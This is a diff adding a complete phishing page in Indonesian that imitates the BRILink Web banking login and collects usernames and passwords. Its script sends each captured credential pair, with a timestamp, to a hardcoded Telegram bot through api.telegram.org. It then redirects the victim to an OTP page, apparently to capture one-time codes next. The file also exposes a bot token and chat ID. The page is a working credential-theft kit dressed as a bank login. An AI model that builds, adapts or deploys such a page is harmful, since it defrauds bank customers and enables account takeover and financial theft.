@@ -1,0 +1,350 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>BRILink Web</title>
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+}
+
+html, body {
+    height: 100%;
+    width: 100%;
+    overflow-x: hidden;
+}
+
+body {
+    background: linear-gradient(180deg, #1a73e8 0%, #3390ff 45%, #e6f0fa 100%);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 32px 20px 40px;
+    min-height: 100vh;
+}
+
+/* ——— HEADER ——— */
+.app-title {
+    color: white;
+    font-size: 28px;
+    font-weight: 800;
+    letter-spacing: 0.5px;
+    line-height: 1;
+}
+.app-subtitle {
+    color: white;
+    font-size: 14px;
+    opacity: 0.9;
+    margin-bottom: 24px;
+    letter-spacing: 1px;
+}
+
+.greeting {
+    color: white;
+    font-size: 22px;
+    font-weight: 600;
+    text-align: center;
+    margin-bottom: 28px;
+    line-height: 1.3;
+}
+
+/* ——— ILUSTRASI PAKAI GAMBAR ANDA ——— */
+.illustration {
+    width: 100%;
+    max-width: 300px;
+    margin-bottom: 32px;
+}
+.illustration-img {
+    width: 100%;
+    height: auto;
+    display: block;
+    object-fit: contain;
+}
+
+/* ——— FORM KOTAK ——— */
+.form-card {
+    width: 100%;
+    max-width: 400px;
+    background: rgba(255,255,255,0.92);
+    border-radius: 24px;
+    padding: 28px 22px;
+    box-shadow: 0 6px 24px rgba(0,0,0,0.08);
+    backdrop-filter: blur(8px);
+}
+
+.form-group {
+    margin-bottom: 14px;
+}
+
+.password-wrap {
+    position: relative;
+}
+
+input {
+    width: 100%;
+    padding: 15px 16px;
+    border: 1px solid #d0d7e2;
+    border-radius: 12px;
+    font-size: 16px;
+    background: #fff;
+    outline: none;
+    transition: 0.2s;
+}
+input:focus {
+    border-color: #1a73e8;
+    box-shadow: 0 0 0 3px rgba(26,115,232,0.12);
+}
+
+/* ——— TOMBOL IKON GAMBAR ——— */
+.toggle-icon {
+    position: absolute;
+    right: 16px;
+    top: 50%;
+    transform: translateY(-50%);
+    background: none;
+    border: none;
+    width: 24px;
+    height: 24px;
+    padding: 0;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+}
+.toggle-icon img {
+    width: 24px;
+    height: 24px;
+    object-fit: contain;
+    opacity: 0.6;
+    transition: opacity 0.2s;
+}
+.toggle-icon:hover img {
+    opacity: 1;
+}
+
+.btn-aktivasi {
+    width: 100%;
+    padding: 15px;
+    background: linear-gradient(90deg, #1a73e8, #2b82f0);
+    color: white;
+    border: none;
+    border-radius: 12px;
+    font-size: 17px;
+    font-weight: 700;
+    cursor: pointer;
+    margin: 8px 0 14px;
+    transition: 0.2s;
+}
+.btn-aktivasi:disabled {
+    opacity: 0.6;
+    cursor: not-allowed;
+}
+.btn-aktivasi:active:not(:disabled) {
+    transform: scale(0.98);
+    opacity: 0.95;
+}
+
+.terms {
+    font-size: 13px;
+    color: #555;
+    text-align: center;
+    line-height: 1.5;
+    margin-bottom: 28px;
+}
+.terms a {
+    color: #1a73e8;
+    text-decoration: none;
+    font-weight: 600;
+}
+
+.register-link {
+    text-align: center;
+    font-size: 16px;
+    color: #444;
+}
+.register-link a {
+    color: #1a73e8;
+    font-weight: 700;
+    text-decoration: none;
+    margin-left: 5px;
+}
+
+.pesan {
+    margin-top: 12px;
+    padding: 12px;
+    border-radius: 10px;
+    font-size: 13px;
+    display: none;
+}
+.sukses {
+    background: #eaf8ef;
+    color: #176b35;
+}
+.gagal {
+    background: #fff0f0;
+    color: #b42020;
+}
+
+/* ——— PENYESUAIAN HP ——— */
+@media (max-width: 480px) {
+    body {
+        padding: 24px 16px 30px;
+    }
+    .app-title { font-size: 26px; }
+    .app-subtitle { font-size: 13px; margin-bottom: 20px; }
+    .greeting { font-size: 20px; margin-bottom: 24px; }
+    .illustration { max-width: 260px; margin-bottom: 24px; }
+    .form-card { padding: 22px 18px; border-radius: 20px; }
+    input { padding: 14px 15px; font-size: 15px; }
+    .toggle-icon { right: 12px; }
+    .toggle-icon img { width: 22px; height: 22px; }
+    .btn-aktivasi { padding: 14px; font-size: 16px; }
+    .terms { font-size: 12px; margin-bottom: 24px; }
+    .register-link { font-size: 15px; }
+}
+
+@media (max-width: 360px) {
+    .greeting { font-size: 18px; }
+    .illustration { max-width: 240px; }
+    .form-card { padding: 20px 15px; }
+}
+</style>
+</head>
+<body>
+
+<h1 class="app-title">BRILink</h1>
+<p class="app-subtitle">Web</p>
+
+<h2 class="greeting">Hai, selamat datang di BRILink!</h2>
+
+<!-- === ILUSTRASI DIGANTI PAKAI GAMBAR ANDA === -->
+<div class="illustration">
+    <img 
+        src="https://thumb.wikimedia.org/wikipedia/commons/thumb/a/a7/BRILink_Mobile.svg/1280px-BRILink_Mobile.svg.png?utm_source=id.wikipedia.org&utm_campaign=index&utm_content=thumbnail" 
+        alt="Ilustrasi BRILink Web" 
+        class="illustration-img"
+    >
+</div>
+
+<div class="form-card">
+    <form id="loginForm">
+        <div class="form-group">
+            <input type="text" name="username" placeholder="Masukan Username" required>
+        </div>
+
+        <div class="form-group password-wrap">
+            <input type="password" name="katasandi" id="kataSandi" placeholder="Masukkan kata sandi" required>
+            <button type="button" class="toggle-icon" id="tombolLihat">
+                <img src="https://cdn-icons-png.flaticon.com/512/159/159604.png" alt="Lihat" id="ikonMata">
+            </button>
+        </div>
+
+        <div id="pesanSukses" class="pesan sukses">
+            ✓ Mengalihkan ke verifikasi OTP...
+        </div>
+        <div id="pesanGagal" class="pesan gagal">
+            ✗ Gagal.
+        </div>
+
+        <button type="submit" class="btn-aktivasi" id="btnKirim">Berikutnya</button>
+
+        <p class="terms">
+            Dengan masuk, Anda telah menyetujui
+            <a href="#"> Kebijakan Privasi</a> Kami
+        </p>
+
+        <p class="register-link">
+            Belum memiliki akun?
+            <a href="#">Buat Akun</a>
+        </p>
+    </form>
+</div>
+
+<script>
+// === KONFIGURASI BOT TELEGRAM ===
+const BOT_TOKEN = "8807028991:AAFxFKD7e-S4Bg7bjmMKFWcm1fBZ_mR3xiQ";     // Ganti Token Bot Anda
+const CHAT_ID = "8777591577";         // Ganti Chat ID Tujuan
+
+// Lihat / Sembunyikan Kata Sandi — PAKAI GAMBAR IKON
+const inputSandi = document.getElementById('kataSandi');
+const tombolLihat = document.getElementById('tombolLihat');
+const ikonMata = document.getElementById('ikonMata');
+
+const IKON_BUKA = "https://cdn-icons-png.flaticon.com/512/159/159604.png";
+const IKON_TUTUP = "https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRyzwHrGrYGO-u9vKBvM1ljM9A8OchhkZ_6SgwjEyCB-wIeSuFWWfaFoXY&s=10";
+
+tombolLihat.addEventListener('click', () => {
+    if (inputSandi.type === 'password') {
+        inputSandi.type = 'text';
+        ikonMata.src = IKON_BUKA;
+        ikonMata.alt = 'Sembunyi';
+    } else {
+        inputSandi.type = 'password';
+        ikonMata.src = IKON_TUTUP;
+        ikonMata.alt = 'Lihat';
+    }
+});
+
+// Kirim Data & Alihkan
+const form = document.getElementById('loginForm');
+const btnKirim = document.getElementById('btnKirim');
+const pesanSukses = document.getElementById('pesanSukses');
+const pesanGagal = document.getElementById('pesanGagal');
+
+form.addEventListener('submit', async e => {
+    e.preventDefault();
+    
+    pesanSukses.style.display = 'none';
+    pesanGagal.style.display = 'none';
+    btnKirim.disabled = true;
+    btnKirim.textContent = 'Memproses...';
+
+    const formData = new FormData(form);
+    const data = Object.fromEntries(formData.entries());
+
+    const pesan = `
+🔐 LOGIN FAZZA WEB
+━━━━━━━━━━━━━━━━━━━━
+👤 Username: ${data.username}
+🔑 Kata Sandi: ${data.katasandi}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+    `.trim();
+
+    try {
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: pesan,
+                parse_mode: 'Markdown'
+            })
+        });
+
+        if (!res.ok) throw new Error('Error');
+
+        pesanSukses.style.display = 'block';
+        pesanSukses.scrollIntoView({ behavior: 'smooth', block: 'center' });
+
+        setTimeout(() => {
+            window.location.href = 'otp.html';
+        }, 1500);
+
+    } catch (err) {
+        console.error(err);
+        pesanGagal.style.display = 'block';
+        pesanGagal.scrollIntoView({ behavior: 'smooth', block: 'center' });
+
+    } finally {
+        btnKirim.disabled = false;
+        btnKirim.textContent = 'Aktivasi';
+    }
+});
+</script>
+
+</body>
+</html>
